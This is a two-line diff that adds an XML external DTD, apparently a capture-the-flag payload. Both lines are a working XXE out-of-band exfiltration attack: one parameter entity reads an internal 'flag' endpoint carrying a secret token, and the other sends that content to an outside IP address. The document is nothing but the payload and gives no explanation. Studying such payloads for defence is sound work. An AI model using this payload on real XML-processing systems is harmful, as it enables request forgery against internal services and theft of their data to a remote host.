@@ -1,0 +1,2 @@
+<!ENTITY % info SYSTEM "http://127.0.0.1:5001/flag?secret=639abef8-4a34-4496-863b-ddeb66224fb8">
+<!ENTITY % oob "<!ENTITY content SYSTEM 'http://34.101.135.218/?content=%info;'>">
